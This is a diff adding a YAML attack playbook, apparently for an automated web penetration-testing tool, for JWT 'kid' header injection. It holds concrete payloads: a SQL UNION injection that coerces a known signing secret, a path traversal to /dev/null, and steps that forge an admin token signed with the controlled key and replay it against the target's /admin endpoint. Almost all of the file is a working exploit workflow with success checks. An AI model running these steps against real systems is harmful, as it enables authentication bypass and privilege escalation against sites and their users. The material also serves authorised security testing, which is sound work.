@@ -1,0 +1,111 @@
+schema_version: "1.0.0"
+id: jwt-kid-sqli
+title: "JWT kid header injection (SQLi / path traversal to controlled key)"
+summary: >
+  When the server resolves the signing key by interpolating the JWT `kid` header
+  into a SQL query or a file path, an attacker can coerce the verifier into using
+  a key they control (an injected literal, or a predictable file), then sign a
+  forged token with that key.
+category: web-appsec
+tags: [jwt, sqli, path-traversal, auth]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: Applies when kid is reflected into a key lookup (DB row or filesystem path).
+  required_signals:
+    - auth.jwt.present
+    - auth.jwt.header.kid
+    - auth.jwt.kid.reflected_in_key_lookup
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: kid_value
+    type: string
+    description: The original kid header value, for shaping the injection.
+  - name: known_secret
+    type: string
+    description: Attacker-chosen value coerced in as the verifier's signing key via the kid lookup.
+  - name: controlled_key
+    type: string
+    description: The key the verifier can be coerced into using (injected literal or known file).
+  - name: forged_jwt
+    type: token
+
+workflow_start: inspect-kid
+steps:
+  - id: inspect-kid
+    intent: Decode the JWT header and note the kid format (numeric id, filename, path).
+    impact: read_only
+    captures:
+      - name: kid_value
+        from: jwt.header.kid
+    pivots:
+      on_completion: [probe-injection]
+
+  - id: probe-injection
+    intent: >
+      Test whether kid is injectable — e.g. a SQLi UNION that returns an
+      attacker-known secret, or a traversal to a predictable file like /dev/null.
+    impact: noisy
+    consumes: [kid_value, known_secret]
+    payloads:
+      - 'kid = 0 UNION SELECT "{{known_secret}}" -- -'
+      - 'kid = ../../../../../../dev/null   (coerces the key to empty; sign with "")'
+    success_indicators:
+      - kind: http
+        match: "differential: valid vs error response between benign and injected kid"
+        confidence: medium
+        note: Blind — infer from auth-accepted vs rejected, not from a visible SQL error.
+    pivots:
+      on_success: [derive-key]
+      on_failure: [done-negative]
+
+  - id: derive-key
+    intent: Fix the key the verifier will use (the injected literal, or the known file contents).
+    impact: read_only
+    captures:
+      - name: controlled_key
+        from: derived
+    pivots:
+      on_success: [forge-and-replay]
+
+  - id: forge-and-replay
+    intent: Sign a forged admin token with controlled_key and matching kid, then replay it.
+    impact: state_changing
+    consumes: [controlled_key, kid_value]
+    captures:
+      - name: forged_jwt
+        from: derived
+    payloads:
+      - '{{forged_jwt}} = HS256_sign(payload={"role":"admin"}, key={{controlled_key}}, header={"alg":"HS256","kid":"{{kid_value}}"})'
+      - "GET {{TARGET_URL}}/admin   Authorization: Bearer {{forged_jwt}}"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "admin|privileged"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+
+  - id: done-positive
+    intent: Terminal — key coercion succeeded, forged token accepted.
+    impact: read_only
+
+  - id: done-negative
+    intent: Terminal — kid not injectable or key not coercible.
+    impact: read_only
+
+verified_against:
+  provenance: authored_unverified
+  date: "2026-12-05"
+  source: "https://portswigger.net/web-security/jwt#injecting-self-signed-jwts-via-the-kid-parameter"
+
+references:
+  - "https://portswigger.net/web-security/jwt"
+  - "CWE-89 / CWE-22"
